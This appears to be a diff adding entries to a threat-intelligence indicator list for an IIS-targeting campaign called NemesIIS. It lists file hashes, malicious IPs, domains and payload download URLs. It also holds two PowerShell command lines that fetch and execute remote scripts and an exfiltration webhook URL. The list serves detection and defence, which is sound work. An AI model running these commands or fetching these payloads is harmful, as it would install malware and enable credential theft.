+sha1,2fdcba80b8e47eaf551ced8f4f689f0b0953c787,w.aspx from http://70.34.206.199:8000/w.aspx,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,8a8ae6bc3f275b911fc7b361103a30e7ec00f981,sv1.dat from http://95.179.136.140:8080/sv1.dat,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,5865b21160553cad959941fae83669f283d8ba9d,up.bin from http://103.142.212.35/up.bin(also seen as Privcalc.dll),https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,dbb03a83914bd45d2614bfbe3f6601d53876a6fb,a8f3c2.txt from http://103.163.66.187/static/a8f3c2.txt,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,a639d5c823d0d1799952d9ac19dc17155785e56d,healthcheck.exe from http://117.238.234.161/healthcheck.exe,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,4f4ee9a85b6500f446cf36619c7c604fd6453e83,winhost.exe from http://130.12.182.25:8080/winhost.exe (Monero miner related),https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,ed639ed404d19b7aa9ed4e1c296642a6266f9922,hh.exe from http://132.243.175.146/hh.exe,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,9a9ed387dae9d84ce651ffa65c00f0bbef1c8e05,“u” from http://140.235.39.236/u,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,84f0075499cdbc3915f5248acbca1204b00718d0,“u” from http://140.235.39.236/u,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,7552f7aa6d6522c9da82a27ca9f445738f0613e6,7d7f94ffc8.ps1 from http://167.172.148.209:80/7d7f94ffc8.ps1,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,cd6ef8714ebe24b030718dbf8a3837ddfd0c14f2,SdMon.exe from http://198.104.107.142:8000/SdMon.exe,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,9693fdfa10e98cdb7347df753ebcecf8d4cb6fb7,nc.ps1 from https://relay.coral-86.eu.org/nc.ps1 and https://nemesis-relay.coral-86-2.workers.dev/nc.ps1. Explicit NemesIIS references in its description. Credential harvesting across cloud and Windows environments. Exfiltration through dedicated relay endpoints. Target AWS IAM role credentials and ECS credentials.,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha256,cbbead3b9a7ca5f38ef307b5d42a08cf5344b64f0a149d629b33a9be7fb484a1,gs-netcat_x86_64-cygwin_full.zip from https://github.com/hackerschoice/binary/raw/refs/heads/main/gsocket/bin/gs-netcat_x86_64-cygwin_full.zip,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,ace4e50f501cc93ad8dde87ebf22e7d7cc5b6db8,iis_webshell.aspx from https://raw.githubusercontent.com/heker-pro/list-webshell/refs/heads/main/iis_webshell.aspx,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,ce819c4f0d2ee854965e936143d2fa1f33c01dd2,NtApiDotNet.dll from https://raw.githubusercontent.com/Hika-sec/potato-exploits/main/bin/SweetPotato/NtApiDotNet.dll,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,db48fa89f35e46ca5652f93056c88c6b1462d8a7,SweetPotato.exe from https://raw.githubusercontent.com/Hika-sec/potato-exploits/main/bin/SweetPotato/SweetPotato.exe,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,f335557e969e8685d8bced0451c6f2c330223128,meshagents from the https://www.intranetntplc.com/meshagents URLs,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,af6d4b325ef935926ea383aaa89f1a3a72944138,FujimiHelper.exe from https://45-207-225-224.sslip.io:7443/dl/fd865e6bc841d84437b1/FujimiHelper.exe,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,66b415d0a4a8b7143b32ce403dd164d9b4e743d3,extract64.exe from https://ultimatesoft.net/extract64.exe. Also seen as wsslogon.exe,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,e6e5165df6924016e383341840698cc14d07d795,extract64.exe from https://ultimatesoft.net/extract64.exe. Also seen as wsslogon.exe,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,20177aa4f5930aa93c274d507c14cb7eea3f68ed,extract64.exe from https://ultimatesoft.net/extract64.exe. Also seen as wsslogon.exe,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+sha1,f1f6b8a4e02dda1a5e240aea3ef327a323c33bea,dpapimig.exe from https://ultimatesoft.net/dpapimig.exe,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://webhook.site/5423ccb8-…/nemesiis-oob?h=<victim site>,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+filename,win_upd.aspx,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,206.206.125.75,found in b904104a5df80621e7d69f3c96ece5868e3c99d8,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,46.30.188.173,found in b904104a5df80621e7d69f3c96ece5868e3c99d8,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,einsteineducationecosystem.com,found in b904104a5df80621e7d69f3c96ece5868e3c99d8,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,fusioneconomynow.com,found in b904104a5df80621e7d69f3c96ece5868e3c99d8,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://64.204.80.111/VMware.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+command_line,iex(irm('http:{0}{0}149.104.111.71{0}x'-f[char]47)),From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://149.104.111.71/nw.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+command_line,"powershell -nop -ep bypass -w hid -c ""iex((iwr -usebasicparsing https://relay.coral-86.eu.org/nc.ps1).content)",From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://144.76.60.58:8500/MyDQBfVEiw/caonimabi.txt,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://221.121.2.177:18080/l.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://94.183.156.20.sslip.io/miner/guard.ps1,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://temp.sh/loVUy/sysx.txt,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://chi.or.kr/1.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://xchat-cdn.oss-accelerate.aliyuncs.com/V9NWIN/7z.dll,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://xchat-cdn.oss-accelerate.aliyuncs.com/V9NWIN/7z.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://89.39.66.235:80/download/explorer.bat,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://downlsrv.com/create.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://81.22.193.248:8443/stage.ps1,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://185.23.253.98/uploader.aspx,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://217.138.201.140:8988/swt,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,9.247.136.111,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,91.92.43.233,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,154.66.106.155,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,45.61.129.114,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,198.200.58.21,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,45.39.198.18,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,158.247.202.78,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,203.91.76.102,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,183.82.123.79,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,51.15.109.222,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,8.221.108.61,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,59.110.156.10,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,204.12.163.85,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,201.235.66.22,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,111.124.198.113,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,103.40.14.87,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,171.232.252.238,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,120.199.9.131,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,110.42.32.117,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,47.79.86.207,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,111.170.153.149,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,8.138.87.19,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,43.226.58.240,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,94.103.168.97,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,222.138.96.137,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,36.154.76.210,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,31.24.80.50,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,117.187.184.207,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,116.62.4.149,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,58.87.96.44,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,114.66.36.40,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,43.163.227.71,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,152.233.30.18,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,103.88.33.101,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,185.229.190.98,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,144.52.87.41,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,82.156.215.91,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,180.188.16.105,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,51.75.116.50,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,156.234.168.2,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,144.52.87.11,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,155.117.98.101,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,104.233.151.35,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,68.221.224.102,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,198.38.83.6,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,191.101.130.216,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,102.220.160.82,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,77.74.96.2,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,146.4.7.30,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,188.166.25.149,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,136.244.112.248,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,103.121.91.75,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,149.104.78.225,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,83.96.72.1,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,188.190.31.57,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,172.105.169.125,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,196.206.225.68,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,196.206.225.70,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,185.211.100.226,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,105.66.133.67,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,42.61.41.5,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,106.51.68.70,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,72.2.1.24,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,91.231.186.50,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,159.65.135.219,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,189.105.65.64,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,210.1.226.5,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,66.154.101.49,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,47.243.64.18,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,177.11.55.112,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,38.98.2.33,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,38.98.2.44,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,67.205.0.146,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,170.39.193.185,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,176.52.129.69,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,111.93.127.58,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,120.29.5.1,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,52.247.250.166,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,38.242.137.130,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,134.255.225.217,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,189.172.26.35,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,172.67.168.131,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,181.193.33.234,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+ip,64.89.161.7,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,near-copper-alligator.myfilebase.com,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,foxxdentalpbx.mtechli.com,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,ai4education.me,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,kaquanhao.oss-cn-hongkong.aliyuncs.com,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,devcloud.omikai.com,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,pre-unico.digital.gob.es,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,www.ipabus.com,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,hsstandup.com,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,tapfuse.io,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,sss.9gvjj3.dnslog.cn,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,twsssssssssss-1380831935.cos.ap-singapore.myqcloud.com,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,support.globalmining-services.top,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,c2.64.89.161.7.sslip.io,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,stablecoin-api.bilira.co,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,hxbdoor.one,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+domain,mindgo.com.tw,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://154.66.106.155:8080/msedge.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://91.92.43.233:90,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://45.61.129.114/o.dat,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://38.33.137.165:30858/Wmdrb,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://179.43.175.22,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://near-copper-alligator.myfilebase.com/ipfs/QmPkifwT7mQMdgm7Cs8ppLyMAb15XMcvVU5qfhfT8B2YUW,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://near-copper-alligator.myfilebase.com/ipfs/QmYVycEat4HtVYPtqF2mam8uPQEi6qadPWELWzzpCgpiw6,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://9.247.136.111/t6.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://foxxdentalpbx.mtechli.com/restapps/msedge.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://198.200.58.21/install.ps1,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://198.200.58.21:8081/install.ps1,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://45.39.198.18:8081/install.ps1,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://45.39.198.18/install.ps1,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://158.247.202.78/administrators_authorized_keys,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://9.247.136.111/t4.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://ai4education.me/lGHVDcUniB/app_windows_amd64.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://203.91.76.102:1058/h,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://kaquanhao.oss-cn-hongkong.aliyuncs.com/svchost.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://45.39.198.18,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://8.221.108.61/vmtoolsd.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://155.117.98.101:2234/cve.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://198.38.83.6:9001,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://devcloud.omikai.com/assets/font/config.json,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://devcloud.omikai.com/assets/font/WinRing0x64.sys,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://devcloud.omikai.com/assets/font/systems.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://9.247.136.111/t9.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://pre-unico.digital.gob.es/Monitoring/HealthCheck.aspx?k=HealthCheck2026,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://188.166.25.149:9001/probe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://136.244.112.248:4444/a.txt,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://136.244.112.248:4444/we3b.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://103.121.91.75/w,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://149.104.78.225:44482/dl/14f853f47839f2b6,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://149.104.78.225:8888/godpoto.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://149.104.78.225:8888/console.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,https://www.ipabus.com/va.txt,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
+url,http://185.211.100.226:1234/cheshi.exe,From Sophos telemetry,https://raw.githubusercontent.com/sophoslabs/IoCs/master/NemesIIS_IOCs_Dec2026.csv
